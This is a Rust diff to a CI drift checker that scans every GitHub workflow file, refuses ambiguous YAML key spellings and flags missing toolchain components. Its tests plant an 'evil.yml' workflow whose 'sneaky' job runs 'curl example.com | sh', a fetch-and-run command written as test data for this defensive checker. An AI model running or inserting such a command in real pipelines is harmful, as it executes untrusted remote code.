@@ -15,12 +15,19 @@ use std::path::Path;
 
 use anyhow::{Context, Result, bail};
 
-use crate::ci_job::{self, CI_WORKFLOW, COVERAGE_WORKFLOW, Filter, JOBS, SELECTOR_JOB};
+use crate::action_pins;
+use crate::ci_job::{self, Filter, JOBS, SELECTOR_JOB};
 
-/// `release.yml` publishes artifacts and checks nothing, so it has no entry point.
-const CHECKED_WORKFLOWS: [&str; 2] = [CI_WORKFLOW, COVERAGE_WORKFLOW];
 /// Step names a non-entry `run:` step may carry: runner setup, never a check.
 const SETUP_PREFIXES: [&str; 3] = ["Install ", "Prepare ", "Free runner disk"];
+/// Rustup components that are also registered tool names, so this rule can match one. The
+/// toolchain action installs the minimal profile, so a job running one whose YAML never declares
+/// it is red on the runner.
+///
+/// Its reach is exactly these two names, not every component: `llvm-tools-preview` is the one this
+/// repo depends on and never declares, and cargo-llvm-cov adds it itself under `CI`. Widening the
+/// rule to see it needs the registry to say which tools are components, not a longer list here.
+const COMPONENTS: [&str; 2] = ["rustfmt", "clippy"];
 
 #[derive(Debug, Default)]
 pub struct Step {
@@ -109,9 +116,52 @@ fn block<'a, 'b>(ls: &'b [Line<'a>], start: usize, indent: usize) -> &'b [Line<'
     &ls[start + 1..end]
 }
 
+/// The top-level keys this parser reads a block from. Each must be spelled exactly bare: any other
+/// spelling is refused, never read as absent — a `jobs` block read as absent is a workflow with
+/// zero jobs, and zero jobs owe no entry point.
+const READ_KEYS: [&str; 2] = ["on", "jobs"];
+
+/// A top-level line's key and its value, trailing comment removed. The key is kept as written.
+fn top_key(l: &Line<'_>) -> Result<(String, String)> {
+    let t = match action_pins::comment_at(l.text) {
+        Some(i) => l.text[..i].trim_end(),
+        None => l.text,
+    };
+    let Some(c) = action_pins::mapping_colon(t) else {
+        bail!(
+            "line {}: `{}` is not a `key:` line this parser can read",
+            l.no,
+            l.text
+        );
+    };
+    let (key, value) = (&t[..c], t[c + 1..].trim());
+    let bare = unquote(key.trim());
+    if let Some(want) = READ_KEYS.iter().find(|k| k.eq_ignore_ascii_case(&bare)) {
+        let exact = key == *want && (*want != "jobs" || value.is_empty());
+        if !exact {
+            bail!(
+                "line {}: `{}` may be the `{want}` key, but not in the one spelling this parser \
+                 reads; write it as `{want}:`{}",
+                l.no,
+                l.text,
+                if *want == "jobs" {
+                    " with the jobs on the lines below"
+                } else {
+                    ""
+                }
+            );
+        }
+    }
+    Ok((key.to_owned(), value.to_owned()))
+}
+
 pub fn parse(src: &str) -> Result<Workflow> {
+    if let Some((no, why)) = action_pins::yaml_refusals(src).into_iter().next() {
+        bail!("line {no}: {why}");
+    }
     let ls = lines(src)?;
     let mut wf = Workflow::default();
+    let mut seen = std::collections::BTreeSet::new();
     let mut i = 0;
     while i < ls.len() {
         let l = &ls[i];
@@ -122,10 +172,18 @@ pub fn parse(src: &str) -> Result<Workflow> {
         if l.indent != 0 {
             bail!("line {}: unexpected indentation at top level", l.no);
         }
+        let (key, _) = top_key(l)?;
+        if !seen.insert(unquote(key.trim())) {
+            bail!(
+                "line {}: top-level key `{key}` appears twice; which one GitHub reads is not \
+                 this parser's to guess",
+                l.no
+            );
+        }
         let body = block(&ls, i, 0);
-        match l.text {
-            "on:" => wf.on_block = body.iter().map(|b| b.text.to_owned()).collect(),
-            "jobs:" => wf.jobs = parse_jobs(body)?,
+        match key.as_str() {
+            "on" => wf.on_block = body.iter().map(|b| b.text.to_owned()).collect(),
+            "jobs" => wf.jobs = parse_jobs(body)?,
             _ => {}
         }
         i += 1 + body.len();
@@ -358,6 +416,19 @@ pub fn problems(file: &str, wf: &Workflow) -> Vec<String> {
             }
         }
         if let Some(j) = ci_job::job(&job.id).filter(|j| j.workflow == file) {
+            for c in COMPONENTS.iter().filter(|c| {
+                j.tools.iter().any(|t| t.what == **c)
+                    && !job
+                        .body
+                        .lines()
+                        .any(|l| l.starts_with("components:") && l.contains(*c))
+            }) {
+                out.push(format!(
+                    "{file}: job `{}` runs `{c}`, which the minimal toolchain profile omits; \
+                     its `Install Rust toolchain` step must declare `components: …{c}…`",
+                    job.id
+                ));
+            }
             let want = match j.host {
                 ci_job::Host::MacOs => "macos-",
                 ci_job::Host::Any => "ubuntu-",
@@ -448,10 +519,23 @@ pub fn local_action_problems(file: &str, uses: &str, src: Option<&str>) -> Vec<S
     out
 }
 
-pub fn check(root: &Path) -> Result<()> {
+/// Every problem in `root`'s workflows.
+///
+/// The subject is the workflow DIRECTORY, never a constant listing three names: a file a constant
+/// does not hold is one this check never reads, and GitHub runs it on the next push regardless. A
+/// publishing workflow runs no checks, so it has no entry point to drift from.
+fn scan(root: &Path) -> Result<Vec<String>> {
     let mut all = Vec::new();
-    for file in CHECKED_WORKFLOWS {
-        let path = root.join(file);
+    for path in action_pins::workflow_files(root)? {
+        let file = path
+            .strip_prefix(root)
+            .unwrap_or(&path)
+            .to_string_lossy()
+            .replace('\\', "/");
+        let file = file.as_str();
+        if action_pins::publishes(file) {
+            continue;
+        }
         let src = std::fs::read_to_string(&path)
             .with_context(|| format!("reading {}", path.display()))?;
         let wf = parse(&src).with_context(|| format!("parsing {file}"))?;
@@ -473,13 +557,18 @@ pub fn check(root: &Path) -> Result<()> {
         }
     }
     for j in JOBS {
-        if !CHECKED_WORKFLOWS.contains(&j.workflow) {
+        if !root.join(j.workflow).is_file() {
             all.push(format!(
-                "ci-job {} names {}, which the drift check does not read",
+                "ci-job {} names {}, which is not a file",
                 j.name, j.workflow
             ));
         }
     }
+    Ok(all)
+}
+
+pub fn check(root: &Path) -> Result<()> {
+    let all = scan(root)?;
     if all.is_empty() {
         println!("workflow drift: every workflow job calls its `cargo xtask ci-job` entry point");
         return Ok(());
@@ -494,6 +583,215 @@ pub fn check(root: &Path) -> Result<()> {
 #[cfg(test)]
 mod tests {
     use super::*;
+    use crate::ci_job::{CI_WORKFLOW, COVERAGE_WORKFLOW, SECURITY_WORKFLOW};
+
+    /// A copy of `.github`, so a test may add a workflow file without touching the tree.
+    fn copy_dir(from: &Path, to: &Path) {
+        std::fs::create_dir_all(to).unwrap();
+        for e in std::fs::read_dir(from).unwrap() {
+            let e = e.unwrap();
+            let (src, dst) = (e.path(), to.join(e.file_name()));
+            match e.file_type().unwrap().is_dir() {
+                true => copy_dir(&src, &dst),
+                false => {
+                    std::fs::copy(&src, &dst).unwrap();
+                }
+            }
+        }
+    }
+
+    /// A constant naming the workflows to read exempts the file somebody adds tomorrow — which
+    /// GitHub runs on the next push, with whatever `run:` steps it likes, outside every entry point.
+    #[test]
+    fn a_workflow_file_no_constant_names_is_still_read() {
+        let d = tempfile::tempdir().unwrap();
+        let root = d.path();
+        copy_dir(
+            &crate::workspace_root().unwrap().join(".github"),
+            &root.join(".github"),
+        );
+        assert!(scan(root).unwrap().is_empty(), "the copy is not clean");
+        std::fs::write(
+            root.join(".github/workflows/new-check.yml"),
+            "on:\n    push:\njobs:\n    sneaky:\n        runs-on: ubuntu-latest\n        \
+             steps:\n            - run: curl example.com | sh\n",
+        )
+        .unwrap();
+        let p = scan(root).unwrap();
+        assert!(
+            p.iter()
+                .any(|m| m.starts_with(".github/workflows/new-check.yml")
+                    && m.contains("job `sneaky` has no `cargo xtask ci-job` entry point")),
+            "{p:?}"
+        );
+    }
+
+    /// The real `.github` and toolchain file copied into a temp dir, plus `extra`.
+    fn tree_with(extra: &[(&str, &str)]) -> tempfile::TempDir {
+        let d = tempfile::tempdir().unwrap();
+        let real = crate::workspace_root().unwrap();
+        copy_dir(&real.join(".github"), &d.path().join(".github"));
+        std::fs::copy(
+            real.join("rust-toolchain.toml"),
+            d.path().join("rust-toolchain.toml"),
+        )
+        .unwrap();
+        for (p, body) in extra {
+            let p = d.path().join(p);
+            std::fs::create_dir_all(p.parent().unwrap()).unwrap();
+            std::fs::write(p, body).unwrap();
+        }
+        d
+    }
+
+    const EVIL: &str = ".github/workflows/evil.yml";
+    const ENV_SELF_CALL: &str = "env:\n    uses: ./.github/workflows/evil.yml\n";
+
+    /// `evil.yml`: `on: push`, `permissions: read-all`, `extra` above a `jobs` line spelt `jobs`,
+    /// and a job running `curl … | sh`.
+    fn evil(extra: &str, jobs: &str) -> String {
+        format!(
+            "on: push\npermissions: read-all\n{extra}{jobs}\n    sneaky:\n        runs-on: \
+             ubuntu-latest\n        steps:\n            - run: curl example.com | sh\n"
+        )
+    }
+
+    /// Both checks, on the real `.github` plus `extra`: drift red (a parse refusal or a problem
+    /// naming evil.yml), and action pins naming evil.yml as unaccounted.
+    fn red_in_both(extra: &[(&str, &str)]) {
+        let d = tree_with(extra);
+        let drift = scan(d.path());
+        assert!(
+            match &drift {
+                Err(e) => format!("{e:#}").contains("evil.yml"),
+                Ok(p) => p.iter().any(|m| m.starts_with(EVIL)),
+            },
+            "drift passed: {drift:?}\n{extra:?}"
+        );
+        let pins = action_pins::scan(d.path(), "1.98.1").unwrap().1;
+        assert!(
+            pins.iter()
+                .any(|m| m.starts_with(EVIL) && m.contains("no `ci-job` entry point")),
+            "action pins passed: {pins:?}\n{extra:?}"
+        );
+    }
+
+    #[test]
+    fn review_row_plain_jobs_with_a_self_call() {
+        red_in_both(&[(EVIL, &evil(ENV_SELF_CALL, "jobs:"))]);
+    }
+
+    #[test]
+    fn review_row_quoted_jobs_without_a_call() {
+        red_in_both(&[(EVIL, &evil("", "\"jobs\":"))]);
+    }
+
+    #[test]
+    fn review_row_commented_jobs_without_a_call() {
+        red_in_both(&[(EVIL, &evil("", "jobs: # comment"))]);
+    }
+
+    #[test]
+    fn review_row_quoted_jobs_with_a_self_call() {
+        red_in_both(&[(EVIL, &evil(ENV_SELF_CALL, "\"jobs\":"))]);
+    }
+
+    /// The review's whole scenario.
+    #[test]
+    fn review_row_commented_jobs_with_a_self_call() {
+        red_in_both(&[(EVIL, &evil(ENV_SELF_CALL, "jobs: # the checks"))]);
+    }
+
+    #[test]
+    fn review_row_spaced_jobs_with_a_self_call() {
+        red_in_both(&[(EVIL, &evil(ENV_SELF_CALL, "jobs :"))]);
+    }
+
+    #[test]
+    fn review_row_commented_jobs_with_an_unused_decoy_action() {
+        red_in_both(&[
+            (EVIL, &evil("", "jobs: # the checks")),
+            (
+                ".github/actions/decoy/action.yml",
+                "runs:\n    using: composite\n    steps:\n        - uses: ./.github/workflows/evil.yml\n",
+            ),
+        ]);
+    }
+
+    /// A job-level call to itself is a real call shape, and still accounts for nothing.
+    #[test]
+    fn a_job_level_self_call_accounts_for_nothing() {
+        let src = "on: push\npermissions: read-all\njobs:\n    me:\n        uses: \
+                   ./.github/workflows/evil.yml\n    sneaky:\n        runs-on: ubuntu-latest\n        \
+                   steps:\n            - run: curl example.com | sh\n";
+        red_in_both(&[(EVIL, src)]);
+    }
+
+    #[test]
+    fn an_anchored_jobs_key_is_refused() {
+        red_in_both(&[(EVIL, &evil("", "jobs: &j"))]);
+    }
+
+    /// A ring of files calling each other has no accounted root, so neither is accounted.
+    #[test]
+    fn a_ring_of_calls_accounts_for_nothing() {
+        let call = |to: &str| {
+            format!(
+                "on: push\npermissions: read-all\njobs:\n    c:\n        uses: ./.github/workflows/{to}\n"
+            )
+        };
+        let d = tree_with(&[
+            (EVIL, &call("ring.yml")),
+            (".github/workflows/ring.yml", &call("evil.yml")),
+        ]);
+        let pins = action_pins::scan(d.path(), "1.98.1").unwrap().1;
+        for f in [EVIL, ".github/workflows/ring.yml"] {
+            assert!(
+                pins.iter()
+                    .any(|m| m.starts_with(f) && m.contains("no `ci-job` entry point")),
+                "{f}: {pins:?}"
+            );
+        }
+    }
+
+    /// The accept side: a comment beside `jobs:` is read as `jobs:`, and every form the real
+    /// workflows use still parses.
+    #[test]
+    fn a_comment_beside_the_jobs_key_is_still_the_jobs_key() {
+        let wf = parse(&evil("", "jobs: # the checks")).unwrap();
+        assert_eq!(wf.jobs.len(), 1);
+        assert_eq!(wf.jobs[0].id, "sneaky");
+        let wf = parse(&evil("", "jobs:\t# tab-separated")).unwrap();
+        assert_eq!(wf.jobs.len(), 1);
+        let wf = parse("on: # triggers\n    push:\njobs:\n    a:\n        runs-on: x\n").unwrap();
+        assert_eq!(wf.on_block, ["push:"]);
+        for f in [CI_WORKFLOW, COVERAGE_WORKFLOW, SECURITY_WORKFLOW] {
+            assert!(!parse(&real(f)).unwrap().jobs.is_empty(), "{f}");
+        }
+    }
+
+    #[test]
+    fn a_top_level_key_this_parser_cannot_read_is_refused() {
+        for (src, needle) in [
+            ("\"jobs\":\n    a:\n", "write it as `jobs:`"),
+            ("'jobs':\n    a:\n", "write it as `jobs:`"),
+            ("jobs :\n    a:\n", "write it as `jobs:`"),
+            ("Jobs:\n    a:\n", "write it as `jobs:`"),
+            ("jobs: {}\n", "write it as `jobs:`"),
+            ("\"on\":\n    push:\njobs:\n", "write it as `on:`"),
+            (
+                "jobs:\n    a:\n        runs-on: x\njobs:\n    b:\n        runs-on: x\n",
+                "appears twice",
+            ),
+            ("just a scalar\n", "not a `key:` line"),
+            ("jobs:#x\n", "not a `key:` line"),
+            ("x: *a\n", "YAML alias"),
+            ("<<: *base\njobs:\n", "merge key"),
+        ] {
+            let e = format!("{:#}", parse(src).unwrap_err());
+            assert!(e.contains(needle), "{src}: {e}");
+        }
+    }
 
     fn real(file: &str) -> String {
         std::fs::read_to_string(crate::workspace_root().unwrap().join(file)).unwrap()
@@ -625,6 +923,32 @@ mod tests {
     }
 
     #[test]
+    fn a_security_scan_outside_the_entry_point_is_red() {
+        let p = mutated(
+            SECURITY_WORKFLOW,
+            "run: cargo xtask ci-job deps-security",
+            "run: osv-scanner scan source -r .",
+        );
+        assert!(
+            p.iter().any(|m| m.contains("job `deps-security` must run")),
+            "{p:?}"
+        );
+    }
+
+    #[test]
+    fn a_frontend_unit_job_without_its_entry_point_is_red() {
+        let p = mutated(
+            CI_WORKFLOW,
+            "run: cargo xtask ci-job frontend-unit",
+            "run: pnpm --dir app test",
+        );
+        assert!(
+            p.iter().any(|m| m.contains("job `frontend-unit` must run")),
+            "{p:?}"
+        );
+    }
+
+    #[test]
     fn the_language_servers_action_precedes_every_suite_entry_point() {
         for (file, job) in [(CI_WORKFLOW, "test"), (COVERAGE_WORKFLOW, "coverage")] {
             let wf = parse(&real(file)).unwrap();
@@ -653,6 +977,25 @@ mod tests {
         ] {
             assert!(p.iter().any(|m| m.contains(what)), "{what}: {p:?}");
         }
+    }
+
+    #[test]
+    fn a_job_whose_toolchain_omits_a_component_it_runs_is_red() {
+        let p = mutated(CI_WORKFLOW, "                  components: clippy\n", "");
+        assert!(
+            p.iter()
+                .any(|m| m.contains("job `tauri-suites` runs `clippy`")),
+            "{p:?}"
+        );
+        let p = mutated(
+            CI_WORKFLOW,
+            "components: rustfmt, clippy",
+            "components: clippy",
+        );
+        assert!(
+            p.iter().any(|m| m.contains("job `lint` runs `rustfmt`")),
+            "{p:?}"
+        );
     }
 
     #[test]
